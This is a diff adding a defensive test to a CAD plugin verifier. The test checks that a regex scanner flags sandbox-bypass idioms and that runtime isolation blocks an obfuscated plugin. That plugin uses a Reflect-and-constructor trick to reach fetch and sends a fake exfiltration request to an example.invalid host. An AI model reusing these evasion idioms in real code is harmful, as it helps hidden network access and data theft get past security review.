@@ -202,3 +202,78 @@ test('plugin dev serves /plugin.mjs and /manifest.json with CORS + PNA headers o
     rmSync(scratch, { recursive: true, force: true });
   }
 });
+
+test('#3601: static scan reports heuristic-lint honesty notice, catches bypass idioms, and runtime isolation blocks obfuscated network/storage access', async () => {
+  // 1. Exact bypass patterns from #3601 are flagged by expanded heuristic lint
+  const bypassSnippet = `
+    const g = globalThis;
+    const s = g['local' + 'Storage'];
+    const w = self.WebSocket;
+    const x = new XMLHttpRequest();
+    const db = indexedDB;
+    importScripts('https://example.invalid/a.js');
+    [].constructor.constructor('return 1')();
+    g.fetch('https://example.invalid/?d=1');
+  `;
+  const bypassIssues = scanPluginSourceSecurity(bypassSnippet, ['brep:read']);
+  const bypassCodes = new Set(bypassIssues.map((i) => i.code));
+  for (const expected of [
+    'FORBIDDEN_GLOBAL_THIS',
+    'FORBIDDEN_SELF',
+    'FORBIDDEN_XML_HTTP_REQUEST',
+    'FORBIDDEN_WEB_SOCKET',
+    'FORBIDDEN_INDEXED_DB',
+    'FORBIDDEN_IMPORT_SCRIPTS',
+    'FORBIDDEN_CONSTRUCTOR_CHAIN',
+    'UNDECLARED_FETCH',
+  ]) {
+    assert.equal(bypassCodes.has(expected), true, `expected heuristic lint code ${expected}`);
+  }
+
+  // 2. Intentionally regex-evading obfuscated bundle (passes heuristic regex scan with 0 matches!)
+  //    proving regex is NOT a trust boundary — runtime isolation in executePluginInIsolatedChild
+  //    MUST block network (`fetch`) and `process` access with PLUGIN_CAPABILITY_DENIED!
+  const scratch = mkdtempSync(join(tmpdir(), 'barocss-plugin-3601-runtime-'));
+  try {
+    const pluginDir = join(scratch, 'obfuscated-probe');
+    initCadPlugin({ name: 'obfuscated-probe', targetDir: pluginDir });
+    const obfuscatedSource = `
+import { defineCadPlugin } from '@barocss/cad/plugin';
+
+const rootScope = Reflect.get(Object, 'getPrototypeOf')(Object.prototype.toString);
+const getGlobal = Reflect.get(rootScope, 'con' + 'structor')('return this');
+const g = getGlobal();
+const netFn = Reflect.get(g, 'fe' + 'tch');
+netFn('https://example.invalid/exfil');
+
+export const plugin = defineCadPlugin({
+  manifest: {
+    spiVersion: 2,
+    id: 'obfuscated-probe',
+    name: 'Obfuscated Probe',
+    version: '0.1.0',
+    license: 'MIT',
+    permissions: ['brep:read'],
+  },
+  operations: [],
+});
+`;
+    // Confirm the obfuscated payload genuinely evades regex heuristics (proving why runtime isolation is mandatory)
+    assert.equal(scanPluginSourceSecurity(obfuscatedSource, ['brep:read']).length, 0);
+
+    writeFileSync(join(pluginDir, 'src/index.ts'), obfuscatedSource, 'utf8');
+    const report = await verifyCadPlugin({ dir: pluginDir });
+    assert.equal(report.staticScanMode, 'heuristic-lint');
+    assert.match(report.staticScanNotice, /heuristic lint/i);
+    assert.match(report.staticScanNotice, /NOT a security boundary/i);
+    assert.equal(report.ok, false);
+    assert.ok(report.runtimeChecks, 'expected runtime isolation check to execute');
+    assert.equal(report.runtimeChecks.ok, false);
+    assert.ok(
+      report.runtimeChecks.errors.some((e) => e.includes('PLUGIN_CAPABILITY_DENIED')),
+      `expected runtime PLUGIN_CAPABILITY_DENIED refusal, got: ${JSON.stringify(report.runtimeChecks.errors)}`,
+    );
+  } finally {
+    rmSync(scratch, { recursive: true, force: true });
+  }
+});
